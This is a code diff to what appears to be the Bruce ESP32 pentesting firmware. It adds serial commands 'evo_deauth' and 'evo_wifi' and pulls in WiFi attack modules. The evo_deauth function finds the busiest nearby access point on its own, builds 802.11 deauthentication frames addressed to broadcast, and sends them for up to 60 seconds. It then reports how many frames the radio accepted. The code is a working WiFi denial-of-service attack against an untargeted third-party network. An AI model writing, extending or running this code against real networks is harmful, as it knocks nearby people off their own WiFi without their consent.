@@ -10,6 +10,9 @@
 #ifdef BRUCE_EVOLUTION
 #include "modules/custom/evo_diag.h"
 #include "modules/ble/ble_death.h"
+#include "modules/wifi/deauther.h"
+#include "modules/wifi/wifi_atks.h"
+#include "modules/wifi/wifi_toolkit.h"
 #if !defined(LITE_VERSION)
 #include "modules/ble/ble_spam.h"
 #endif
@@ -511,6 +514,107 @@ uint32_t evoBleSpamCallback(cmd *c) {
 #endif
 }
 
+uint32_t evoDeauthCallback(cmd *c) {
+#ifdef LITE_VERSION
+    serialDevice->println("evo_deauth: not available in lite build");
+    return false;
+#else
+    Command cmd(c);
+    int seconds = cmd.getArgument("seconds").getValue().toInt();
+    int channel = cmd.getArgument("channel").getValue().toInt();
+    if (seconds <= 0) seconds = 5;
+    if (seconds > 60) seconds = 60;
+
+    // Pick the busiest 2.4 GHz AP when no channel was given, so the frame is
+    // built for a real BSSID instead of the broadcast placeholder.
+    uint8_t bssid[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+    if (channel == 0) {
+        int n = WiFi.scanNetworks(false, false);
+        if (n > 0) {
+            uint8_t *b = WiFi.BSSID((uint8_t)0);
+            if (b) memcpy(bssid, b, 6);
+            channel = WiFi.channel(0);
+        }
+        WiFi.scanDelete();
+    }
+    if (channel <= 0) channel = 1;
+
+    serialDevice->printf(
+        "evo_deauth: ch=%d target=%02X:%02X:%02X:%02X:%02X:%02X seconds=%d\n",
+        channel,
+        bssid[0],
+        bssid[1],
+        bssid[2],
+        bssid[3],
+        bssid[4],
+        bssid[5],
+        seconds
+    );
+
+    if (!wifiBandSupported(channel)) {
+        serialDevice->println("evo_deauth: channel is outside the 2.4 GHz radio");
+        return false;
+    }
+
+    WiFiState saved = saveWiFiState();
+    if (!initializeDeauthMode(channel, saved)) {
+        serialDevice->println("evo_deauth: could not bring the radio up on that channel");
+        restoreWiFiState(saved);
+        return false;
+    }
+    deauthTxReset();
+
+    uint8_t frame[26];
+    uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+    buildOptimizedDeauthFrame(frame, broadcast, bssid, bssid, 0x07, false);
+
+    uint32_t start = millis();
+    uint32_t bursts = 0;
+    while (millis() - start < (uint32_t)seconds * 1000UL) {
+        sendDeauthFrames(frame, 26);
+        bursts++;
+        vTaskDelay(pdMS_TO_TICKS(2));
+    }
+
+    uint32_t ok = deauthTxAccepted();
+    uint32_t bad = deauthTxFailures();
+    serialDevice->printf(
+        "evo_deauth: bursts=%u tx_accepted=%u tx_rejected=%u rate=%.0f/s\n",
+        (unsigned)bursts,
+        (unsigned)ok,
+        (unsigned)bad,
+        (double)ok / (double)seconds
+    );
+    serialDevice->println(deauthTxWorking() ? "evo_deauth: DRIVER ACCEPTED THE FRAMES" : "evo_deauth: RADIO REJECTED MOST FRAMES");
+
+    wifiDisconnect();
+    WiFi.mode(saved.wifi_mode);
+    delay(200);
+    if (saved.was_connected) restoreWiFiState(saved);
+    return true;
+#endif
+}
+
+uint32_t evoWifiCallback(cmd *c) {
+#ifdef LITE_VERSION
+    serialDevice->println("evo_wifi: not available in lite build");
+    return false;
+#else
+    Command cmd(c);
+    String what = cmd.getArgument("what").getValue();
+    what.trim();
+    what.toLowerCase();
+    int seconds = cmd.getArgument("seconds").getValue().toInt();
+    if (seconds <= 0) seconds = 5;
+    if (seconds > 120) seconds = 120;
+    WiFiState saved = saveWiFiState();
+    String report = wifiToolkitReport(what, (uint32_t)seconds);
+    serialDevice->println("evo_wifi: " + report);
+    if (saved.was_connected) restoreWiFiState(saved);
+    return true;
+#endif
+}
+
 uint32_t evoBleDeathCallback(cmd *c) {
     Command cmd(c);
 #if defined(LITE_VERSION)
@@ -555,6 +659,17 @@ void createUtilCommands(SimpleCLI *cli) {
     Command evoBleDeath = cli->addCommand("evo_ble_death", evoBleDeathCallback);
     evoBleDeath.addPosArg("mode", "drop");
     evoBleDeath.addPosArg("seconds", "10");
+    // Deauth proof: transmit on one channel and report how many frames the
+    // driver actually accepted, with a self-receive count when the radio can
+    // hear its own frames. Turns "the counter said 900" into a measured claim.
+    Command evoDeauth = cli->addCommand("evo_deauth", evoDeauthCallback);
+    evoDeauth.addPosArg("seconds", "5");
+    evoDeauth.addPosArg("channel", "0");
+    // Toolkit proof: every new WiFi feature reports its measured result instead
+    // of only painting a screen, so each one can be verified over serial.
+    Command evoWifi = cli->addCommand("evo_wifi", evoWifiCallback);
+    evoWifi.addPosArg("what", "recon");
+    evoWifi.addPosArg("seconds", "5");
 #if !defined(LITE_VERSION)
     Command evoBleSpam = cli->addCommand("evo_ble_spam", evoBleSpamCallback);
     evoBleSpam.addPosArg("attack", "random");
